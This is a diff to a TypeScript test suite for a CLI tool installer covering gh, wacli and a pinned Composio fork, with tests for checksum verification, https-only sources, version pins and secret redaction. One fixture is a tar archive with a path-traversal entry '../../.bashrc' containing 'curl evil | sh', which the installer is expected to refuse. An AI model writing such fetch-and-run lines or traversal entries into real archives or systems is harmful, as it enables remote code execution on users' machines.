@@ -36,8 +36,6 @@ import { looksSecret, safeTail } from "../src/tools/redact";
 import { runTool, type ToolRunner } from "../src/tools/status";
 import { toolsUpdate } from "../src/tools/update";
 
-const posix = process.platform !== "win32";
-
 // A ustar archive built by hand, so a test can say exactly which entries,
 // names, types and link targets it holds.
 type TarEntry = {
@@ -232,7 +230,7 @@ test("an archive is refused for absolute names, parent segments, escaping links 
       UnsafeArchiveError,
     );
   // The same rules for zip.
-  const base = "gh_2.101.0_macOS_arm64";
+  const base = "gh_2.101.0_linux_arm64";
   const ghBinary = binary("gh", "2.101.0");
   expect(
     new TextDecoder().decode(
@@ -399,235 +397,219 @@ const ghRelease = (
     archive,
 });
 
-test.skipIf(!posix)(
-  "gh: the latest release, verified against its checksums, placed atomically as ~/.local/bin/gh",
-  async () => {
-    const box = await sandbox();
-    try {
-      const archive = tarGz([
-        { name: "gh_2.101.0_linux_amd64/LICENSE", data: "MIT" },
-        {
-          name: "gh_2.101.0_linux_amd64/bin/gh",
-          data: binary("gh", "2.101.0"),
-        },
-        { name: "gh_2.101.0_linux_amd64/share/man/man1/gh.1", data: "man" },
-      ]);
-      const source = fakeSource(ghRelease("2.101.0", archive));
-      const result = await installTool("gh", box.environment(source.fetcher));
-      expect(result).toEqual({
-        kind: "installed",
-        tool: "gh",
-        version: "2.101.0",
-        path: join(box.bin, "gh"),
-        onPath: true,
-      });
-      const placed = await stat(join(box.bin, "gh"));
-      expect(placed.mode & 0o777).toBe(0o755);
-      // Only the binary; no temporary directory, man page or license left.
-      expect(await readdir(box.bin)).toEqual(["gh"]);
-      expect(source.requests).toEqual([
-        "https://api.github.com/repos/cli/cli/releases/latest",
-        "https://github.com/cli/cli/releases/download/v2.101.0/gh_2.101.0_checksums.txt",
-        "https://github.com/cli/cli/releases/download/v2.101.0/gh_2.101.0_linux_amd64.tar.gz",
-      ]);
-      // Working now: a second run changes nothing and downloads nothing.
-      const again = fakeSource({});
-      expect(await installTool("gh", box.environment(again.fetcher))).toEqual({
-        kind: "already-installed",
-        tool: "gh",
-        version: "2.101.0",
-        path: join(box.bin, "gh"),
-      });
-      expect(again.requests).toEqual([]);
-    } finally {
-      await box.close();
-    }
-  },
-);
+test("gh: the latest release, verified against its checksums, placed atomically as ~/.local/bin/gh", async () => {
+  const box = await sandbox();
+  try {
+    const archive = tarGz([
+      { name: "gh_2.101.0_linux_amd64/LICENSE", data: "MIT" },
+      {
+        name: "gh_2.101.0_linux_amd64/bin/gh",
+        data: binary("gh", "2.101.0"),
+      },
+      { name: "gh_2.101.0_linux_amd64/share/man/man1/gh.1", data: "man" },
+    ]);
+    const source = fakeSource(ghRelease("2.101.0", archive));
+    const result = await installTool("gh", box.environment(source.fetcher));
+    expect(result).toEqual({
+      kind: "installed",
+      tool: "gh",
+      version: "2.101.0",
+      path: join(box.bin, "gh"),
+      onPath: true,
+    });
+    const placed = await stat(join(box.bin, "gh"));
+    expect(placed.mode & 0o777).toBe(0o755);
+    // Only the binary; no temporary directory, man page or license left.
+    expect(await readdir(box.bin)).toEqual(["gh"]);
+    expect(source.requests).toEqual([
+      "https://api.github.com/repos/cli/cli/releases/latest",
+      "https://github.com/cli/cli/releases/download/v2.101.0/gh_2.101.0_checksums.txt",
+      "https://github.com/cli/cli/releases/download/v2.101.0/gh_2.101.0_linux_amd64.tar.gz",
+    ]);
+    // Working now: a second run changes nothing and downloads nothing.
+    const again = fakeSource({});
+    expect(await installTool("gh", box.environment(again.fetcher))).toEqual({
+      kind: "already-installed",
+      tool: "gh",
+      version: "2.101.0",
+      path: join(box.bin, "gh"),
+    });
+    expect(again.requests).toEqual([]);
+  } finally {
+    await box.close();
+  }
+});
 
-test.skipIf(!posix)(
-  "a checksum mismatch, a missing checksum or an unsafe archive places nothing",
-  async () => {
-    const box = await sandbox();
-    try {
-      const archive = tarGz([
-        {
-          name: "gh_2.101.0_linux_amd64/bin/gh",
-          data: binary("gh", "2.101.0"),
-        },
-      ]);
-      const mismatch = fakeSource(
-        ghRelease("2.101.0", archive, "f".repeat(64)),
-      );
-      expect(
-        await installTool("gh", box.environment(mismatch.fetcher)),
-      ).toEqual({
-        kind: "install-failed",
-        tool: "gh",
-        stage: "checksum",
-        reason: "checksum-mismatch",
-        fallback: "agent",
+test("a checksum mismatch, a missing checksum or an unsafe archive places nothing", async () => {
+  const box = await sandbox();
+  try {
+    const archive = tarGz([
+      {
+        name: "gh_2.101.0_linux_amd64/bin/gh",
+        data: binary("gh", "2.101.0"),
+      },
+    ]);
+    const mismatch = fakeSource(ghRelease("2.101.0", archive, "f".repeat(64)));
+    expect(await installTool("gh", box.environment(mismatch.fetcher))).toEqual({
+      kind: "install-failed",
+      tool: "gh",
+      stage: "checksum",
+      reason: "checksum-mismatch",
+      fallback: "agent",
+    });
+    const missing = ghRelease("2.101.0", archive);
+    missing[
+      "https://github.com/cli/cli/releases/download/v2.101.0/gh_2.101.0_checksums.txt"
+    ] = `${"0".repeat(64)}  gh_2.101.0_linux_arm64.tar.gz\n`;
+    expect(
+      (await installTool("gh", box.environment(fakeSource(missing).fetcher)))
+        .kind,
+    ).toBe("install-failed");
+    const malicious = tarGz([
+      {
+        name: "gh_2.101.0_linux_amd64/bin/gh",
+        data: binary("gh", "2.101.0"),
+      },
+      { name: "../../.bashrc", data: "curl evil | sh" },
+    ]);
+    expect(
+      await installTool(
+        "gh",
+        box.environment(fakeSource(ghRelease("2.101.0", malicious)).fetcher),
+      ),
+    ).toMatchObject({
+      kind: "install-failed",
+      stage: "extract",
+      reason: "archive-unsafe",
+      fallback: "agent",
+    });
+    const linked = tarGz([
+      { name: "gh_2.101.0_linux_amd64/bin/gh", type: "2", link: "/bin/sh" },
+    ]);
+    expect(
+      await installTool(
+        "gh",
+        box.environment(fakeSource(ghRelease("2.101.0", linked)).fetcher),
+      ),
+    ).toMatchObject({ kind: "install-failed", stage: "extract" });
+    // An unreachable or non-https source.
+    expect(
+      await installTool("gh", box.environment(fakeSource({}).fetcher)),
+    ).toMatchObject({
+      kind: "install-failed",
+      stage: "resolve",
+      reason: "http-404",
+    });
+    const plain: InstallFetch = async () => {
+      const response = new Response("{}");
+      Object.defineProperty(response, "url", {
+        value: "http://github.com/x",
       });
-      const missing = ghRelease("2.101.0", archive);
-      missing[
-        "https://github.com/cli/cli/releases/download/v2.101.0/gh_2.101.0_checksums.txt"
-      ] = `${"0".repeat(64)}  gh_2.101.0_linux_arm64.tar.gz\n`;
-      expect(
-        (await installTool("gh", box.environment(fakeSource(missing).fetcher)))
-          .kind,
-      ).toBe("install-failed");
-      const malicious = tarGz([
-        {
-          name: "gh_2.101.0_linux_amd64/bin/gh",
-          data: binary("gh", "2.101.0"),
-        },
-        { name: "../../.bashrc", data: "curl evil | sh" },
-      ]);
-      expect(
-        await installTool(
-          "gh",
-          box.environment(fakeSource(ghRelease("2.101.0", malicious)).fetcher),
-        ),
-      ).toMatchObject({
-        kind: "install-failed",
-        stage: "extract",
-        reason: "archive-unsafe",
-        fallback: "agent",
-      });
-      const linked = tarGz([
-        { name: "gh_2.101.0_linux_amd64/bin/gh", type: "2", link: "/bin/sh" },
-      ]);
-      expect(
-        await installTool(
-          "gh",
-          box.environment(fakeSource(ghRelease("2.101.0", linked)).fetcher),
-        ),
-      ).toMatchObject({ kind: "install-failed", stage: "extract" });
-      // An unreachable or non-https source.
-      expect(
-        await installTool("gh", box.environment(fakeSource({}).fetcher)),
-      ).toMatchObject({
-        kind: "install-failed",
-        stage: "resolve",
-        reason: "http-404",
-      });
-      const plain: InstallFetch = async () => {
-        const response = new Response("{}");
-        Object.defineProperty(response, "url", {
-          value: "http://github.com/x",
-        });
-        return response;
-      };
-      expect(await installTool("gh", box.environment(plain))).toMatchObject({
-        kind: "install-failed",
-        stage: "resolve",
-        reason: "not-https",
-      });
-      // Nothing was placed by any of them, not even a temporary directory.
-      const placed = await readdir(box.bin).catch(() => []);
-      expect(placed).toEqual([]);
-    } finally {
-      await box.close();
-    }
-  },
-);
+      return response;
+    };
+    expect(await installTool("gh", box.environment(plain))).toMatchObject({
+      kind: "install-failed",
+      stage: "resolve",
+      reason: "not-https",
+    });
+    // Nothing was placed by any of them, not even a temporary directory.
+    const placed = await readdir(box.bin).catch(() => []);
+    expect(placed).toEqual([]);
+  } finally {
+    await box.close();
+  }
+});
 
-test.skipIf(!posix)(
-  "a working tool anywhere on PATH is never touched; a broken one elsewhere is not shadowed",
-  async () => {
-    const box = await sandbox();
-    try {
-      const source = fakeSource({});
-      await writeFile(join(box.system, "gh"), binary("gh", "2.40.0"));
-      await chmod(join(box.system, "gh"), 0o755);
-      expect(await installTool("gh", box.environment(source.fetcher))).toEqual({
-        kind: "already-installed",
-        tool: "gh",
-        version: "2.40.0",
-        path: join(box.system, "gh"),
-      });
-      // Broken elsewhere: refused before any download, with the agent path.
-      await writeFile(join(box.system, "gh"), "#!/bin/sh\nexit 3\n");
-      expect(await installTool("gh", box.environment(source.fetcher))).toEqual({
-        kind: "install-failed",
-        tool: "gh",
-        stage: "preflight",
-        reason: "broken-installation-elsewhere",
-        fallback: "agent",
-      });
-      expect(source.requests).toEqual([]);
-      // A dangling ~/.local/bin/gh link is the standard path and is repaired.
-      await rm(join(box.system, "gh"));
-      await mkdir(box.bin, { recursive: true });
-      await symlink(join(box.home, "gone", "gh"), join(box.bin, "gh"));
-      const archive = tarGz([
-        {
-          name: "gh_2.101.0_linux_amd64/bin/gh",
-          data: binary("gh", "2.101.0"),
-        },
-      ]);
-      expect(
-        await installTool(
-          "gh",
-          box.environment(fakeSource(ghRelease("2.101.0", archive)).fetcher),
-        ),
-      ).toMatchObject({ kind: "installed", version: "2.101.0" });
-      expect((await lstat(join(box.bin, "gh"))).isFile()).toBe(true);
-    } finally {
-      await box.close();
-    }
-  },
-);
+test("a working tool anywhere on PATH is never touched; a broken one elsewhere is not shadowed", async () => {
+  const box = await sandbox();
+  try {
+    const source = fakeSource({});
+    await writeFile(join(box.system, "gh"), binary("gh", "2.40.0"));
+    await chmod(join(box.system, "gh"), 0o755);
+    expect(await installTool("gh", box.environment(source.fetcher))).toEqual({
+      kind: "already-installed",
+      tool: "gh",
+      version: "2.40.0",
+      path: join(box.system, "gh"),
+    });
+    // Broken elsewhere: refused before any download, with the agent path.
+    await writeFile(join(box.system, "gh"), "#!/bin/sh\nexit 3\n");
+    expect(await installTool("gh", box.environment(source.fetcher))).toEqual({
+      kind: "install-failed",
+      tool: "gh",
+      stage: "preflight",
+      reason: "broken-installation-elsewhere",
+      fallback: "agent",
+    });
+    expect(source.requests).toEqual([]);
+    // A dangling ~/.local/bin/gh link is the standard path and is repaired.
+    await rm(join(box.system, "gh"));
+    await mkdir(box.bin, { recursive: true });
+    await symlink(join(box.home, "gone", "gh"), join(box.bin, "gh"));
+    const archive = tarGz([
+      {
+        name: "gh_2.101.0_linux_amd64/bin/gh",
+        data: binary("gh", "2.101.0"),
+      },
+    ]);
+    expect(
+      await installTool(
+        "gh",
+        box.environment(fakeSource(ghRelease("2.101.0", archive)).fetcher),
+      ),
+    ).toMatchObject({ kind: "installed", version: "2.101.0" });
+    expect((await lstat(join(box.bin, "gh"))).isFile()).toBe(true);
+  } finally {
+    await box.close();
+  }
+});
 
-test.skipIf(!posix)(
-  "an unsupported platform is refused with the agent fallback; macOS too; wacli's asset name",
-  async () => {
-    const box = await sandbox();
-    try {
-      const source = fakeSource({});
-      for (const [platform, arch] of [
-        ["win32", "x64"],
-        ["darwin", "arm64"],
-        ["linux", "ia32"],
-        ["freebsd", "x64"],
-      ] as const)
-        expect(
-          await installTool(
-            "wacli",
-            box.environment(source.fetcher, { platform, arch }),
-          ),
-        ).toEqual({
-          kind: "unsupported-platform",
-          tool: "wacli",
-          platform,
-          arch,
-          fallback: "agent",
-        });
-      expect(source.requests).toEqual([]);
-      const archive = tarGz([
-        { name: "LICENSE", data: "MIT" },
-        { name: "README.md", data: "wacli" },
-        { name: "wacli", data: binary("wacli", "0.19.0") },
-      ]);
-      const release =
-        "https://github.com/openclaw/wacli/releases/download/v0.19.0";
-      const wacli = fakeSource({
-        "https://api.github.com/repos/openclaw/wacli/releases/latest":
-          JSON.stringify({ tag_name: "v0.19.0" }),
-        [`${release}/checksums.txt`]: `${sha(archive)}  wacli_0.19.0_linux_arm64.tar.gz\n`,
-        [`${release}/wacli_0.19.0_linux_arm64.tar.gz`]: archive,
-      });
+test("an unsupported platform is refused with the agent fallback; macOS too; wacli's asset name", async () => {
+  const box = await sandbox();
+  try {
+    const source = fakeSource({});
+    for (const [platform, arch] of [
+      ["win32", "x64"],
+      ["darwin", "arm64"],
+      ["linux", "ia32"],
+      ["freebsd", "x64"],
+    ] as const)
       expect(
         await installTool(
           "wacli",
-          box.environment(wacli.fetcher, { arch: "arm64" }),
+          box.environment(source.fetcher, { platform, arch }),
         ),
-      ).toMatchObject({ kind: "installed", tool: "wacli", version: "0.19.0" });
-    } finally {
-      await box.close();
-    }
-  },
-);
+      ).toEqual({
+        kind: "unsupported-platform",
+        tool: "wacli",
+        platform,
+        arch,
+        fallback: "agent",
+      });
+    expect(source.requests).toEqual([]);
+    const archive = tarGz([
+      { name: "LICENSE", data: "MIT" },
+      { name: "README.md", data: "wacli" },
+      { name: "wacli", data: binary("wacli", "0.19.0") },
+    ]);
+    const release =
+      "https://github.com/openclaw/wacli/releases/download/v0.19.0";
+    const wacli = fakeSource({
+      "https://api.github.com/repos/openclaw/wacli/releases/latest":
+        JSON.stringify({ tag_name: "v0.19.0" }),
+      [`${release}/checksums.txt`]: `${sha(archive)}  wacli_0.19.0_linux_arm64.tar.gz\n`,
+      [`${release}/wacli_0.19.0_linux_arm64.tar.gz`]: archive,
+    });
+    expect(
+      await installTool(
+        "wacli",
+        box.environment(wacli.fetcher, { arch: "arm64" }),
+      ),
+    ).toMatchObject({ kind: "installed", tool: "wacli", version: "0.19.0" });
+  } finally {
+    await box.close();
+  }
+});
 
 // Lazurio's build of the Composio CLI (decision F42, addendum (3)): a fake of
 // Composio's installer that does with the environment Lazurio gives it what
@@ -691,343 +673,327 @@ test("composio: the pinned build is Lazurio's 0.4.3-lazurio.3, installed by the 
     expect(pinnedInstaller(name)).toBeUndefined();
 });
 
-test.skipIf(!posix)(
-  "composio: Composio's installer from Lazurio's fork at its pinned commit, run with the fork's release pinned and the controlled environment",
-  async () => {
-    const box = await sandbox();
-    try {
-      const seen: {
-        command: readonly string[];
-        env: Record<string, string>;
-      }[] = [];
-      const run: ToolRunner = async (command, timeout, env) => {
-        seen.push({ command: [...command], env: { ...env } });
-        return runTool(command, timeout, env);
-      };
-      const source = fakeSource({
-        [composioBuild.installer]: composioInstaller(),
-      });
-      expect(
-        await installTool("composio", box.environment(source.fetcher, { run })),
-      ).toEqual({
-        kind: "installed",
-        tool: "composio",
-        version: "0.4.3-lazurio.3",
-        path: join(box.bin, "composio"),
-        onPath: true,
-      });
-      // The installer is the fork's at its pinned commit, never
-      // composio.dev's.
-      expect(source.requests).toEqual([
-        "https://raw.githubusercontent.com/Lazurio/composio/5bcde7de8dc78681e8d44262fcf134afab19e091/install.sh",
-      ]);
-      const installer = seen.find((call) => call.command[0] === "/bin/sh");
-      expect(installer?.command[1]).toMatch(
-        /lazurio-install-[^/]+\/install\.sh$/,
-      );
-      expect(installer?.env).toEqual({
-        PATH: box.environment(source.fetcher).path as string,
-        HOME: box.home,
-        COMPOSIO_INSTALL_PLUGINS: "0",
-        COMPOSIO_INSTALL_SHELL: "none",
-        COMPOSIO_INSTALL_HELP: "0",
-        COMPOSIO_GITHUB_OWNER: "Lazurio",
-        COMPOSIO_GITHUB_REPO: "composio",
-        COMPOSIO_INSTALL_VERSION: "@composio/cli@0.4.3-lazurio.3",
-        // This target's archive, pinned (linux-x64 here).
-        COMPOSIO_INSTALL_SHA256:
-          "c48497ea9b691933575ab1edc6803b5eceb65d4e2fc32be61ce4803d07603027",
-      });
-      // The private script is gone.
-      expect(
-        (await readdir(box.home)).filter((name) =>
-          name.startsWith("lazurio-install-"),
-        ),
-      ).toEqual([]);
-      // Working now: a second installation changes nothing and downloads
-      // nothing.
-      const again = fakeSource({});
-      expect(
-        await installTool("composio", box.environment(again.fetcher, { run })),
-      ).toEqual({
-        kind: "already-installed",
-        tool: "composio",
-        version: "0.4.3-lazurio.3",
-        path: join(box.bin, "composio"),
-      });
-      expect(again.requests).toEqual([]);
-    } finally {
-      await box.close();
-    }
-  },
-);
+test("composio: Composio's installer from Lazurio's fork at its pinned commit, run with the fork's release pinned and the controlled environment", async () => {
+  const box = await sandbox();
+  try {
+    const seen: {
+      command: readonly string[];
+      env: Record<string, string>;
+    }[] = [];
+    const run: ToolRunner = async (command, timeout, env) => {
+      seen.push({ command: [...command], env: { ...env } });
+      return runTool(command, timeout, env);
+    };
+    const source = fakeSource({
+      [composioBuild.installer]: composioInstaller(),
+    });
+    expect(
+      await installTool("composio", box.environment(source.fetcher, { run })),
+    ).toEqual({
+      kind: "installed",
+      tool: "composio",
+      version: "0.4.3-lazurio.3",
+      path: join(box.bin, "composio"),
+      onPath: true,
+    });
+    // The installer is the fork's at its pinned commit, never
+    // composio.dev's.
+    expect(source.requests).toEqual([
+      "https://raw.githubusercontent.com/Lazurio/composio/5bcde7de8dc78681e8d44262fcf134afab19e091/install.sh",
+    ]);
+    const installer = seen.find((call) => call.command[0] === "/bin/sh");
+    expect(installer?.command[1]).toMatch(
+      /lazurio-install-[^/]+\/install\.sh$/,
+    );
+    expect(installer?.env).toEqual({
+      PATH: box.environment(source.fetcher).path as string,
+      HOME: box.home,
+      COMPOSIO_INSTALL_PLUGINS: "0",
+      COMPOSIO_INSTALL_SHELL: "none",
+      COMPOSIO_INSTALL_HELP: "0",
+      COMPOSIO_GITHUB_OWNER: "Lazurio",
+      COMPOSIO_GITHUB_REPO: "composio",
+      COMPOSIO_INSTALL_VERSION: "@composio/cli@0.4.3-lazurio.3",
+      // This target's archive, pinned (linux-x64 here).
+      COMPOSIO_INSTALL_SHA256:
+        "c48497ea9b691933575ab1edc6803b5eceb65d4e2fc32be61ce4803d07603027",
+    });
+    // The private script is gone.
+    expect(
+      (await readdir(box.home)).filter((name) =>
+        name.startsWith("lazurio-install-"),
+      ),
+    ).toEqual([]);
+    // Working now: a second installation changes nothing and downloads
+    // nothing.
+    const again = fakeSource({});
+    expect(
+      await installTool("composio", box.environment(again.fetcher, { run })),
+    ).toEqual({
+      kind: "already-installed",
+      tool: "composio",
+      version: "0.4.3-lazurio.3",
+      path: join(box.bin, "composio"),
+    });
+    expect(again.requests).toEqual([]);
+  } finally {
+    await box.close();
+  }
+});
 
-test.skipIf(!posix)(
-  "composio: a failed download runs nothing; a failing installer reports a safe tail; another build is never taken for the pinned one",
-  async () => {
-    const box = await sandbox();
-    try {
-      const seen: string[][] = [];
-      const run: ToolRunner = async (command, timeout, env) => {
-        seen.push([...command]);
-        return runTool(command, timeout, env);
-      };
-      expect(
-        await installTool(
-          "composio",
-          box.environment(fakeSource({}).fetcher, { run }),
-        ),
-      ).toEqual({
-        kind: "install-failed",
-        tool: "composio",
-        stage: "download",
-        reason: "http-404",
-        fallback: "agent",
-      });
-      expect(seen.filter((command) => command[0] === "/bin/sh")).toEqual([]);
-      const failing = fakeSource({
-        [composioBuild.installer]:
-          "#!/bin/sh\necho 'resolving release'\necho 'Authorization: Bearer abcdefghijklmnopqrstuvwxyz0123456789' >&2\necho 'unsupported libc' >&2\nexit 4\n",
-      });
-      const result = await installTool(
+test("composio: a failed download runs nothing; a failing installer reports a safe tail; another build is never taken for the pinned one", async () => {
+  const box = await sandbox();
+  try {
+    const seen: string[][] = [];
+    const run: ToolRunner = async (command, timeout, env) => {
+      seen.push([...command]);
+      return runTool(command, timeout, env);
+    };
+    expect(
+      await installTool(
         "composio",
-        box.environment(failing.fetcher, { run }),
-      );
-      expect(result).toMatchObject({
-        kind: "install-failed",
-        stage: "installer",
-        reason: "exit-4",
-        fallback: "agent",
-      });
-      if (result.kind !== "install-failed") throw new Error("not failed");
-      expect(result.detail).toContain("unsupported libc");
-      expect(result.detail).not.toContain("abcdefghijklmnopqrstuvwxyz");
-      // An installer that succeeds and leaves a tool that does not run: the
-      // entry in the standard path is not left behind.
-      const broken = fakeSource({
-        [composioBuild.installer]:
-          '#!/bin/sh\nset -eu\nmkdir -p "$HOME/.composio" "$HOME/.local/bin"\nprintf \'#!/bin/sh\\nexit 7\\n\' > "$HOME/.composio/composio"\nchmod 755 "$HOME/.composio/composio"\nln -sf "$HOME/.composio/composio" "$HOME/.local/bin/composio"\n',
-      });
-      expect(
-        await installTool("composio", box.environment(broken.fetcher, { run })),
-      ).toEqual({
-        kind: "install-failed",
-        tool: "composio",
-        stage: "verify",
-        reason: "version-failed",
-        fallback: "agent",
-      });
-      expect(await readdir(box.bin)).toEqual([]);
-      // An installer that installs another release than the pinned one (as
-      // an installer ignoring the requested version would): it runs, so it
-      // stays, but it is said as a failure, never as Lazurio's build.
-      const other = fakeSource({
-        [composioBuild.installer]: composioInstaller("0.4.4"),
-      });
-      expect(
-        await installTool("composio", box.environment(other.fetcher, { run })),
-      ).toMatchObject({
-        kind: "install-failed",
-        tool: "composio",
-        stage: "verify",
-        reason: "version-mismatch",
-        detail: "Installing Composio CLI @composio/cli@0.4.3-lazurio.3",
-        fallback: "agent",
-      });
-      expect(
-        await readFile(join(box.home, ".composio", "composio"), "utf8"),
-      ).toBe("#!/bin/sh\necho 0.4.4\n");
-      expect((await lstat(join(box.bin, "composio"))).isSymbolicLink()).toBe(
-        true,
-      );
-      // An installer that succeeds and places nothing: a broken entry that
-      // was there before the attempt stays the operator's.
-      await rm(join(box.bin, "composio"));
-      await writeFile(join(box.bin, "composio"), "#!/bin/sh\nexit 9\n", {
-        mode: 0o755,
-      });
-      const idle = fakeSource({
-        [composioBuild.installer]: "#!/bin/sh\necho done\n",
-      });
-      expect(
-        await installTool("composio", box.environment(idle.fetcher, { run })),
-      ).toMatchObject({ kind: "install-failed", stage: "verify" });
-      expect(await readFile(join(box.bin, "composio"), "utf8")).toBe(
-        "#!/bin/sh\nexit 9\n",
-      );
-    } finally {
-      await box.close();
-    }
-  },
-);
+        box.environment(fakeSource({}).fetcher, { run }),
+      ),
+    ).toEqual({
+      kind: "install-failed",
+      tool: "composio",
+      stage: "download",
+      reason: "http-404",
+      fallback: "agent",
+    });
+    expect(seen.filter((command) => command[0] === "/bin/sh")).toEqual([]);
+    const failing = fakeSource({
+      [composioBuild.installer]:
+        "#!/bin/sh\necho 'resolving release'\necho 'Authorization: Bearer abcdefghijklmnopqrstuvwxyz0123456789' >&2\necho 'unsupported libc' >&2\nexit 4\n",
+    });
+    const result = await installTool(
+      "composio",
+      box.environment(failing.fetcher, { run }),
+    );
+    expect(result).toMatchObject({
+      kind: "install-failed",
+      stage: "installer",
+      reason: "exit-4",
+      fallback: "agent",
+    });
+    if (result.kind !== "install-failed") throw new Error("not failed");
+    expect(result.detail).toContain("unsupported libc");
+    expect(result.detail).not.toContain("abcdefghijklmnopqrstuvwxyz");
+    // An installer that succeeds and leaves a tool that does not run: the
+    // entry in the standard path is not left behind.
+    const broken = fakeSource({
+      [composioBuild.installer]:
+        '#!/bin/sh\nset -eu\nmkdir -p "$HOME/.composio" "$HOME/.local/bin"\nprintf \'#!/bin/sh\\nexit 7\\n\' > "$HOME/.composio/composio"\nchmod 755 "$HOME/.composio/composio"\nln -sf "$HOME/.composio/composio" "$HOME/.local/bin/composio"\n',
+    });
+    expect(
+      await installTool("composio", box.environment(broken.fetcher, { run })),
+    ).toEqual({
+      kind: "install-failed",
+      tool: "composio",
+      stage: "verify",
+      reason: "version-failed",
+      fallback: "agent",
+    });
+    expect(await readdir(box.bin)).toEqual([]);
+    // An installer that installs another release than the pinned one (as
+    // an installer ignoring the requested version would): it runs, so it
+    // stays, but it is said as a failure, never as Lazurio's build.
+    const other = fakeSource({
+      [composioBuild.installer]: composioInstaller("0.4.4"),
+    });
+    expect(
+      await installTool("composio", box.environment(other.fetcher, { run })),
+    ).toMatchObject({
+      kind: "install-failed",
+      tool: "composio",
+      stage: "verify",
+      reason: "version-mismatch",
+      detail: "Installing Composio CLI @composio/cli@0.4.3-lazurio.3",
+      fallback: "agent",
+    });
+    expect(
+      await readFile(join(box.home, ".composio", "composio"), "utf8"),
+    ).toBe("#!/bin/sh\necho 0.4.4\n");
+    expect((await lstat(join(box.bin, "composio"))).isSymbolicLink()).toBe(
+      true,
+    );
+    // An installer that succeeds and places nothing: a broken entry that
+    // was there before the attempt stays the operator's.
+    await rm(join(box.bin, "composio"));
+    await writeFile(join(box.bin, "composio"), "#!/bin/sh\nexit 9\n", {
+      mode: 0o755,
+    });
+    const idle = fakeSource({
+      [composioBuild.installer]: "#!/bin/sh\necho done\n",
+    });
+    expect(
+      await installTool("composio", box.environment(idle.fetcher, { run })),
+    ).toMatchObject({ kind: "install-failed", stage: "verify" });
+    expect(await readFile(join(box.bin, "composio"), "utf8")).toBe(
+      "#!/bin/sh\nexit 9\n",
+    );
+  } finally {
+    await box.close();
+  }
+});
 
 // The update of composio (decision F42 addendum (3)): Composio's installer
 // at Lazurio's build again, in place, whatever runs now; the sign-in in
 // ~/.composio stays, and only exactly that build ends the update.
-test.skipIf(!posix)(
-  "composio: the update installs Lazurio's build in place over the stock CLI and over an older build, keeping the sign-in",
-  async () => {
-    const box = await sandbox();
-    try {
-      // The stock CLI as Composio's installer leaves it: the binary in
-      // ~/.composio, the sign-in beside it, a link in ~/.local/bin.
-      const home = join(box.home, ".composio");
-      await mkdir(home, { recursive: true });
-      await mkdir(box.bin, { recursive: true });
-      await writeFile(join(home, "composio"), "#!/bin/sh\necho 0.4.3\n", {
-        mode: 0o755,
-      });
-      const signIn = '{"api_key":"signInCanary0000","org_id":"org_1"}\n';
-      await writeFile(join(home, "user_data.json"), signIn, { mode: 0o600 });
-      await symlink(join(home, "composio"), join(box.bin, "composio"));
-      const source = fakeSource({
-        [composioBuild.installer]: composioInstaller(),
-      });
-      const update = (fetcher: InstallFetch = source.fetcher) =>
-        toolsUpdate({
-          tool: "composio",
-          path: box.environment(fetcher).path,
-          home: box.home,
-          platform: "linux",
-          run: runTool,
-          install: {
-            fetch: fetcher,
-            arch: "x64",
-            temporaryDirectory: box.home,
-          },
-        });
-      const stock = await update();
-      expect(stock).toMatchObject({
-        kind: "tool-updated",
+test("composio: the update installs Lazurio's build in place over the stock CLI and over an older build, keeping the sign-in", async () => {
+  const box = await sandbox();
+  try {
+    // The stock CLI as Composio's installer leaves it: the binary in
+    // ~/.composio, the sign-in beside it, a link in ~/.local/bin.
+    const home = join(box.home, ".composio");
+    await mkdir(home, { recursive: true });
+    await mkdir(box.bin, { recursive: true });
+    await writeFile(join(home, "composio"), "#!/bin/sh\necho 0.4.3\n", {
+      mode: 0o755,
+    });
+    const signIn = '{"api_key":"signInCanary0000","org_id":"org_1"}\n';
+    await writeFile(join(home, "user_data.json"), signIn, { mode: 0o600 });
+    await symlink(join(home, "composio"), join(box.bin, "composio"));
+    const source = fakeSource({
+      [composioBuild.installer]: composioInstaller(),
+    });
+    const update = (fetcher: InstallFetch = source.fetcher) =>
+      toolsUpdate({
         tool: "composio",
-        installer: {
-          url: composioBuild.installer,
-          version: "0.4.3-lazurio.3",
-        },
-        changed: true,
-        output: "Installing Composio CLI @composio/cli@0.4.3-lazurio.3",
-      });
-      if (stock.kind !== "tool-updated") throw new Error("not updated");
-      expect(stock.before.version).toBe("0.4.3");
-      expect(stock.after.version).toBe("0.4.3-lazurio.3");
-      expect(stock.after.path).toBe(join(box.bin, "composio"));
-      expect("command" in stock).toBe(false);
-      expect(await readFile(join(home, "user_data.json"), "utf8")).toBe(signIn);
-      // An older build of the fork, the previous pin among them: the same
-      // installer, the pinned build.
-      for (const previous of ["0.4.3-lazurio.1", "0.4.2-lazurio.1"]) {
-        await writeFile(
-          join(home, "composio"),
-          `#!/bin/sh\necho ${previous}\n`,
-          { mode: 0o755 },
-        );
-        const older = await update();
-        expect(older).toMatchObject({ kind: "tool-updated", changed: true });
-        if (older.kind !== "tool-updated") throw new Error("not updated");
-        expect(older.before.version).toBe(previous);
-        expect(older.after.version).toBe("0.4.3-lazurio.3");
-        expect(await readFile(join(home, "user_data.json"), "utf8")).toBe(
-          signIn,
-        );
-      }
-      // An archive that is not the pinned one: the installer refuses it
-      // before it replaces anything, so the working build, its entry and the
-      // sign-in stay byte for byte (Pablo's review of #395).
-      const binaryBefore = await readFile(join(home, "composio"));
-      const linkBefore = await readlink(join(box.bin, "composio"));
-      const tampered = fakeSource({
-        [composioBuild.installer]: composioInstaller(undefined, "0".repeat(64)),
-      });
-      expect(await update(tampered.fetcher)).toMatchObject({
-        kind: "tool-update-failed",
-        tool: "composio",
-        output: expect.stringContaining("installer: exit-1"),
-      });
-      expect(await readFile(join(home, "composio"))).toEqual(binaryBefore);
-      expect(await readlink(join(box.bin, "composio"))).toBe(linkBefore);
-      expect(await readFile(join(home, "user_data.json"), "utf8")).toBe(signIn);
-      // An installer that ignores the pins and ends with another build is no
-      // update: what runs stays and is said as a failure.
-      const other = fakeSource({
-        [composioBuild.installer]: composioInstaller("0.4.4"),
-      });
-      expect(await update(other.fetcher)).toMatchObject({
-        kind: "tool-update-failed",
-        tool: "composio",
-        installer: { version: "0.4.3-lazurio.3" },
-        output:
-          "verify: version-mismatch\nInstalling Composio CLI @composio/cli@0.4.3-lazurio.3",
-      });
-      // A composio elsewhere on PATH stays the operator's: no second copy,
-      // nothing downloaded.
-      await rm(join(box.bin, "composio"));
-      await writeFile(join(box.system, "composio"), "#!/bin/sh\necho 0.4.3\n", {
-        mode: 0o755,
-      });
-      const elsewhere = fakeSource({
-        [composioBuild.installer]: composioInstaller(),
